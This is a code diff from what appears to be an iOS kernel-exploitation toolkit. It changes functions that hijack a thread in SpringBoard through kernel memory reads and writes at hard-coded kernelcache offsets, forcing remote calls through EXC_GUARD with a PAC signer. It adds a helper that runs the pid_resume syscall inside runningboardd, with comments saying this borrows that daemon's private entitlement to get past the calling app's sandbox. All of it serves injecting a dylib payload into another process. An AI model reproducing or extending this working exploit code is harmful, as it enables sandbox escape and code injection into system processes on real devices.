@@ -10413,6 +10413,8 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     uint64_t targetProc = 0, targetTask = 0, targetThread = 0, targetTro = 0;
     uint64_t targetListHead = 0, targetPrev = 0;
     uint32_t targetCtid = 0;
+    uint32_t targetState = 0;
+    const char *targetPick = "head-oldest";
     uint32_t selfSharedCacheSlide = 0, targetSharedCacheSlide = 0;
     uint64_t dummyThread = 0, dummyTro = 0;
     uint64_t targetRopKey = 0, targetJopKey = 0;
@@ -10486,16 +10488,106 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     /* No separate p_comm recheck is needed here: a named lookup already
      * matched p_comm, and an explicit PID target follows the caller's PID. */
     targetListHead = targetTask + o->task_threads;
-    if (!RCReadPointer(targetListHead, &targetThread,
+    uint64_t firstThread = 0;
+    if (!RCReadPointer(targetListHead, &firstThread,
                        &operationError, @"SpringBoard first thread")) {
         goto cleanup;
     }
-    /* thread offsets are the 24A94425 table -0x10; see offsets header. */
+    /* 24A446 H18 thread fields verified in the exact kernelcache:
+     * state at 0x1e8 (TH_WAIT=1, TH_SUSP=2, TH_RUN=4, TH_UNINT=8,
+     * TH_TERMINATE=0x10, TH_TERMINATE2=0x20), suspend_count at 0x210,
+     * wait_timer_armed at 0x42a, flags at 0x42b (active bit0, started
+     * bit2, suspend_parked bit6), ctid at 0x4e8.  A suspended background
+     * thread is parked in thread_apc_ast, so it cannot return to user mode
+     * to service AST_GUARD until it is resumed.  Prefer a runnable thread;
+     * otherwise prefer one with an armed wait timer over an indefinite
+     * mach_msg sleeper. */
+    uint64_t scanThread = firstThread;
+    uint64_t selectedThread = 0, selectedPrev = 0;
+    uint32_t selectedCtid = 0, selectedState = 0;
+    int selectedScore = -1;
+    unsigned scannedThreads = 0;
+    for (unsigned scanIndex = 0; scanIndex < 128 &&
+         scanThread && scanThread != targetListHead; ++scanIndex) {
+        uint64_t nextThread = 0, scanTro = 0, rawPrev = 0;
+        uint32_t scanCtid = 0, scanState = 0;
+        uint16_t scanSuspend = 0;
+        uint8_t scanFlags = 0, scanTimer = 0;
+        if (!RCReadPointer(scanThread + o->thread_task_threads,
+                           &nextThread, &operationError,
+                           @"thread scan next") ||
+            !RCReadPointer(scanThread + o->thread_t_tro, &scanTro,
+                           &operationError, @"thread scan tro") ||
+            !RCReadPointer(scanThread + o->thread_task_threads + 8,
+                           &rawPrev, &operationError,
+                           @"thread scan prev") ||
+            !RCRead32(scanThread + o->thread_ctid, &scanCtid,
+                      &operationError, @"thread scan ctid") ||
+            !RCRead32(scanThread + 0x1e8, &scanState,
+                      &operationError, @"thread scan state") ||
+            !RCRead(scanThread + 0x210, &scanSuspend, sizeof(scanSuspend),
+                    &operationError, @"thread scan suspend_count") ||
+            !RCRead(scanThread + 0x42a, &scanTimer, sizeof(scanTimer),
+                    &operationError, @"thread scan wait timer") ||
+            !RCRead(scanThread + 0x42b, &scanFlags, sizeof(scanFlags),
+                    &operationError, @"thread scan flags")) {
+            break;
+        }
+        ++scannedThreads;
+        BOOL scanActive = (scanFlags & 0x1) != 0;
+        BOOL scanStarted = (scanFlags & 0x4) != 0;
+        BOOL scanTerminated = (scanState & 0x30) != 0;
+        int scanScore = -1;
+        if (scanActive && scanStarted && !scanTerminated) {
+            if (scanState & 0x4) scanScore = 3;
+            else if (scanTimer & 0x1) scanScore = 2;
+            else scanScore = 1;
+        }
+        if (scanIndex < 32) {
+            RCLog(logger,
+                  @"RC DUO THREAD_SCAN index=%u thread=0x%016llx tro=0x%016llx ctid=0x%x state=0x%x flags=0x%x suspend=%u timer=%u score=%d",
+                  scanIndex, (unsigned long long)scanThread,
+                  (unsigned long long)scanTro, scanCtid, scanState,
+                  scanFlags, scanSuspend, scanTimer, scanScore);
+        }
+        if (scanScore > selectedScore && scanScore > 0) {
+            selectedScore = scanScore;
+            selectedThread = scanThread;
+            selectedCtid = scanCtid;
+            selectedState = scanState;
+            selectedPrev = rawPrev;
+            targetPick = scanScore == 3 ? "runnable" :
+                (scanScore == 2 ? "timer-armed" : "head-active");
+        }
+        if (!nextThread || nextThread == scanThread) break;
+        scanThread = nextThread;
+    }
+    if (!selectedThread) {
+        selectedThread = firstThread;
+        selectedScore = 0;
+        selectedPrev = 0;
+        targetPick = "fallback-first";
+        if (!RCRead32(selectedThread + o->thread_ctid, &selectedCtid,
+                      &operationError, @"first-thread ctid") ||
+            !RCRead32(selectedThread + 0x1e8, &selectedState,
+                      &operationError, @"first-thread state") ||
+            !RCReadPointer(selectedThread + o->thread_task_threads + 8,
+                           &selectedPrev, &operationError,
+                           @"first-thread predecessor")) {
+            goto cleanup;
+        }
+    }
+    targetThread = selectedThread;
+    targetPrev = selectedPrev;
+    targetCtid = selectedCtid;
+    targetState = selectedState;
+    RCLog(logger,
+          @"RC DUO THREADS selected=0x%016llx prev=0x%016llx ctid=0x%x state=0x%x picked=%s scanned=%u score=%d",
+          (unsigned long long)targetThread,
+          (unsigned long long)targetPrev, targetCtid, targetState,
+          targetPick, scannedThreads, selectedScore);
     if (!RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
                        &operationError, @"SpringBoard thread_ro") ||
-        !RCReadPointer(targetThread + o->thread_task_threads + 8,
-                       &targetPrev, &operationError,
-                       @"SpringBoard first-thread predecessor") ||
         !RCRead32(targetThread + o->thread_ctid, &targetCtid,
                   &operationError, @"SpringBoard first-thread ctid")) {
         goto cleanup;
@@ -10524,9 +10616,9 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
                   &targetOriginalMachineFlagsWord, &operationError,
                   @"target original machine flags") ||
         troOwner != targetThread || troTask != targetTask ||
-        targetPrev != targetListHead || targetCtid == 0) {
+        !RCIsKernelPointer(targetPrev) || targetCtid == 0) {
         if (!operationError) operationError = RCError(41,
-            @"SpringBoard head-thread snapshot did not match");
+            @"target thread snapshot did not match");
         goto cleanup;
     }
     if (originalActionsPointer != 0 &&
@@ -10599,9 +10691,9 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
         goto cleanup;
     }
     RCLog(logger,
-        @"RC DUO TARGET name=%s pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x list=head-oldest",
+        @"RC DUO TARGET name=%s pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x state=0x%x list=%s",
         targetNameBuffer, targetPID, targetProc, targetTask, targetThread,
-        targetTro, targetCtid);
+        targetTro, targetCtid, targetState, targetPick);
 
     exceptionPort = RCCreateExceptionPort(&operationError);
     if (!MACH_PORT_VALID(exceptionPort)) goto cleanup;
@@ -10800,8 +10892,10 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     RCLog(logger, @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued",
           RCASTGuard, guardCode);
 
-    if (!RCWaitException(exceptionPort, &firstException, 10000,
-                         &operationError, @"SpringBoard EXC_GUARD")) {
+    NSString *guardWaitLabel = [NSString stringWithFormat:
+        @"%s EXC_GUARD", targetNameBuffer];
+    if (!RCWaitException(exceptionPort, &firstException, 45000,
+                         &operationError, guardWaitLabel)) {
         goto cleanup;
     }
     firstExceptionReceived = YES;
@@ -11377,6 +11471,39 @@ BOOL krw_duo_remote_call(void (^progress)(NSInteger),
                               logger, error);
 }
 
+static BOOL RCRemoteSyscallInProcess(const char *processName, int number,
+                                     uint64_t argument, int *resultOut,
+                                     krw_log_block_t logger,
+                                     NSError **error) {
+    __block int outcome = -1;
+    __block BOOL callDone = NO;
+    RCDuoRemoteBody body = ^BOOL(
+        RCDuoPACSigner *signer, uint64_t targetThread,
+        uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+        RCDuoExceptionMessage *pending, BOOL *pendingActive,
+        uint64_t targetProc, pid_t targetPID, krw_log_block_t bodyLogger,
+        NSError **bodyError) {
+        uint64_t syscallFn = 0;
+        if (!RCDuoResolveRemoteSymbol("syscall", &syscallFn, bodyError))
+            return NO;
+        uint64_t callResult = 0;
+        if (!RCDuoCallRemote(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, syscallFn,
+                (uint64_t)(uint32_t)number, argument, 0, 0, &callResult,
+                bodyLogger, bodyError, @"helper-syscall")) return NO;
+        outcome = (int32_t)(uint32_t)callResult;
+        callDone = YES;
+        RCLog(bodyLogger,
+              @"RC DUO REMOTE_SYSCALL process=%s number=%d arg=0x%llx result=%d",
+              processName, number, (unsigned long long)argument, outcome);
+        return YES;
+    };
+    BOOL ran = RCRunDuoRemoteCall(NO, processName, -1, body, nil, NULL,
+                                  logger, error);
+    if (resultOut) *resultOut = outcome;
+    return ran && callDone;
+}
+
 static int RCDuoLocalSyscall(int number, long argument) {
     typedef int (*RCDuoSyscallFn)(int, ...);
     static RCDuoSyscallFn fn;
@@ -11391,75 +11518,64 @@ static int RCDuoLocalSyscall(int number, long argument) {
     return fn(number, argument);
 }
 
-static BOOL RCDuoResumeBackgroundTask(uint64_t task, pid_t pid,
+/* The exact 24A446 H18 kernelcache proves the suspension layout in
+ * osfmk/kern/task.c and osfmk/kern/thread_act.c:
+ *   task + 0x80  = suspend_count (int32)
+ *   task + 0x84  = user_stop_count (int32)
+ *   task + 0x412 = pidsuspended (bool, bit 0)
+ *   task + 0x413 = frozen (bool)
+ *   task + 0x50  = threads queue head
+ *   thread + 0x400 = task_threads queue node
+ *   thread + 0x210 = suspend_count (uint16, thread_hold/thread_release)
+ *   thread + 0x42a = wait_timer_armed (bool)
+ *   thread + 0x42b = flags byte (active bit0, started bit2, parked bit6)
+ *   thread + 0x42c = ast (uint32)
+ * pid_suspend sets pidsuspended + user_stop_count + suspend_count and parks
+ * every thread in thread_apc_ast.  pid_resume (syscall 434) is the only safe
+ * path: release_task_hold(PIDSUSPEND) clears pidsuspended, decrements
+ * user_stop_count to zero, calls task_release_locked, decrements
+ * suspend_count to zero, and thread_release wakes every parked thread through
+ * thread_wakeup_thread.  Demo's sandbox lacks the entitlement, while
+ * runningboardd carries com.apple.private.process.suspend-resume.any, so the
+ * syscall is dispatched inside runningboardd through RemoteCall. */
+static BOOL RCDuoReadTaskSuspendState(uint64_t task,
+                                      uint32_t *suspendOut,
+                                      uint32_t *userStopOut,
+                                      uint32_t *pidsuspendedOut,
+                                      uint32_t *frozenOut,
                                       krw_log_block_t logger) {
-    /* Background App Store processes are suspended through pid_suspend:
-     * task->pidsuspended = true, task->user_stop_count > 0 and
-     * task->suspend_count > 0, with each thread parked in thread_apc_ast.
-     * The 24A446 field offsets below were verified in the exact kernelcache:
-     * suspend_count at 0x80, user_stop_count at 0x84, pidsuspended at
-     * 0x414 (low byte of the qword at 0x410).  Clearing pidsuspended lets
-     * SIGCONT's task_resume_internal(NORMAL) consume the remaining user stay
-     * and invoke task_release_locked -> thread_release for every thread. */
     if (!task) return NO;
-    for (unsigned attempt = 1; attempt <= 4; ++attempt) {
-        uint64_t counts = 0;
-        uint32_t stateWord = 0;
-        uint64_t stateQword = 0;
-        NSError *readError = nil;
-        NSError *sessionError = nil;
-        BOOL readOK = NO, ended = NO;
-        if (RCReadSessionBegin(&readError, @"resume task state")) {
-            readOK = RCRead64(task + 0x80, &counts, &readError,
-                              @"resume task counts") &&
-                RCRead32(task + 0x414, &stateWord, &readError,
-                         @"resume task state") &&
-                RCRead64(task + 0x410, &stateQword, &readError,
-                         @"resume task state qword");
-            ended = RCReadSessionEnd(&sessionError, @"resume task state");
-        }
-        if (!readOK || !ended) {
-            RCLog(logger,
-                  @"RC DUO RESUME state_read_failed task=0x%016llx attempt=%u err=%@",
-                  (unsigned long long)task, attempt,
-                  (sessionError ?: readError).localizedDescription ?: @"?");
-            return NO;
-        }
-        uint32_t suspendCount = (uint32_t)counts;
-        uint32_t userStopCount = (uint32_t)(counts >> 32);
-        uint32_t pidsuspended = stateWord & 0xff;
-        RCLog(logger,
-              @"RC DUO RESUME state task=0x%016llx attempt=%u suspend=%u user_stop=%u pidsuspended=%u word=0x%08x",
-              (unsigned long long)task, attempt, suspendCount,
-              userStopCount, pidsuspended, stateWord);
-        if (suspendCount == 0) return YES;
-        if (pidsuspended) {
-            uint64_t cleared = stateQword & ~(UINT64_C(0xff) << 32);
-            NSError *writeError = nil;
-            if (!RCWrite64(task + 0x410, cleared, &writeError,
-                           @"resume clear pidsuspended")) {
-                RCLog(logger,
-                      @"RC DUO RESUME clear_pidsuspended_failed task=0x%016llx err=%@",
-                      (unsigned long long)task,
-                      writeError.localizedDescription ?: @"?");
-                return NO;
-            }
-            RCLog(logger,
-                  @"RC DUO RESUME pidsuspended_cleared task=0x%016llx old=0x%016llx new=0x%016llx",
-                  (unsigned long long)task,
-                  (unsigned long long)stateQword,
-                  (unsigned long long)cleared);
-        }
-        errno = 0;
-        int result = kill(pid, SIGCONT);
-        int killErrno = errno;
-        RCLog(logger,
-              @"RC DUO RESUME sigcont pid=%d result=%d errno=%d attempt=%u",
-              pid, result, killErrno, attempt);
-        if (result != 0) return NO;
-        usleep(20000);
+    uint64_t counts = 0, stateQword = 0;
+    NSError *readError = nil;
+    NSError *sessionError = nil;
+    BOOL readOK = NO, ended = NO;
+    if (RCReadSessionBegin(&readError, @"resume task state")) {
+        readOK = RCRead64(task + 0x80, &counts, &readError,
+                          @"resume task counts") &&
+            RCRead64(task + 0x410, &stateQword, &readError,
+                     @"resume task state qword");
+        ended = RCReadSessionEnd(&sessionError, @"resume task state");
     }
-    return NO;
+    if (!readOK || !ended) {
+        RCLog(logger,
+              @"RC DUO RESUME state_read_failed task=0x%016llx err=%@",
+              (unsigned long long)task,
+              (sessionError ?: readError).localizedDescription ?: @"?");
+        return NO;
+    }
+    uint32_t suspendCount = (uint32_t)counts;
+    uint32_t userStopCount = (uint32_t)(counts >> 32);
+    uint32_t pidsuspended = (uint32_t)((stateQword >> 16) & 0xffU);
+    uint32_t frozen = (uint32_t)((stateQword >> 24) & 0xffU);
+    RCLog(logger,
+          @"RC DUO RESUME state task=0x%016llx suspend=%u user_stop=%u pidsuspended=%u frozen=%u q410=0x%016llx",
+          (unsigned long long)task, suspendCount, userStopCount,
+          pidsuspended, frozen, (unsigned long long)stateQword);
+    if (suspendOut) *suspendOut = suspendCount;
+    if (userStopOut) *userStopOut = userStopCount;
+    if (pidsuspendedOut) *pidsuspendedOut = pidsuspended;
+    if (frozenOut) *frozenOut = frozen;
+    return YES;
 }
 
 BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
@@ -11508,18 +11624,72 @@ BOOL krw_duo_inject_dylib(const char *targetName, NSData *payload,
                   (unsigned long long)resolvedTask,
                   resolveError.localizedDescription ?: @"none");
         }
-        if (resolvedPID > 1) {
-            errno = 0;
-            int direct = RCDuoLocalSyscall(434, (long)resolvedPID);
-            int directErrno = errno;
-            RCLog(logger,
-                  @"RC DUO RESUME direct pid=%d result=%d errno=%d",
-                  resolvedPID, direct, directErrno);
-            if (direct != 0 && resolvedTask) {
-                BOOL resumed = RCDuoResumeBackgroundTask(
-                    resolvedTask, resolvedPID, logger);
-                RCLog(logger, @"RC DUO RESUME kernel_wake result=%d pid=%d",
-                      resumed, resolvedPID);
+        if (resolvedPID > 1 && resolvedTask) {
+            uint32_t suspendCount = 0, userStopCount = 0;
+            uint32_t pidsuspended = 0, frozen = 0;
+            if (!RCDuoReadTaskSuspendState(resolvedTask, &suspendCount,
+                                           &userStopCount, &pidsuspended,
+                                           &frozen, logger)) {
+                if (error) *error = RCError(227,
+                    @"could not read target task suspension state");
+                return NO;
+            }
+            BOOL suspended = suspendCount > 0 || userStopCount > 0 ||
+                (pidsuspended & 1U) != 0;
+            if (suspended) {
+                errno = 0;
+                int direct = RCDuoLocalSyscall(434, (long)resolvedPID);
+                int directErrno = errno;
+                RCLog(logger,
+                      @"RC DUO RESUME direct pid=%d result=%d errno=%d",
+                      resolvedPID, direct, directErrno);
+                if (direct != 0) {
+                    int helperResult = -1;
+                    NSError *helperError = nil;
+                    BOOL helperRan = RCRemoteSyscallInProcess(
+                        "runningboardd", 434,
+                        (uint64_t)(uint32_t)resolvedPID,
+                        &helperResult, logger, &helperError);
+                    RCLog(logger,
+                          @"RC DUO RESUME helper process=runningboardd pid=%d ran=%d result=%d err=%@",
+                          resolvedPID, helperRan, helperResult,
+                          helperError.localizedDescription ?: @"none");
+                    if (!helperRan || helperResult != 0) {
+                        if (error) *error = RCError(228,
+                            [NSString stringWithFormat:
+                                @"runningboardd pid_resume failed: ran=%d result=%d err=%@",
+                                helperRan, helperResult,
+                                helperError.localizedDescription ?: @"none"]);
+                        return NO;
+                    }
+                }
+                if (!RCDuoReadTaskSuspendState(resolvedTask, &suspendCount,
+                                               &userStopCount,
+                                               &pidsuspended, &frozen,
+                                               logger)) {
+                    if (error) *error = RCError(229,
+                        @"could not verify target task resume state");
+                    return NO;
+                }
+                if (suspendCount > 0 || userStopCount > 0 ||
+                    (pidsuspended & 1U) != 0) {
+                    RCLog(logger,
+                          @"RC DUO RESUME incomplete pid=%d suspend=%u user_stop=%u pidsuspended=%u; aborting before target EXC_GUARD",
+                          resolvedPID, suspendCount, userStopCount,
+                          pidsuspended);
+                    if (error) *error = RCError(230,
+                        @"target task remained suspended after pid_resume");
+                    return NO;
+                }
+                RCLog(logger,
+                      @"RC DUO RESUME PASS pid=%d suspend=%u user_stop=%u pidsuspended=%u",
+                      resolvedPID, suspendCount, userStopCount,
+                      pidsuspended);
+            } else {
+                RCLog(logger,
+                      @"RC DUO RESUME already-running pid=%d suspend=%u user_stop=%u pidsuspended=%u",
+                      resolvedPID, suspendCount, userStopCount,
+                      pidsuspended);
             }
         }
     }
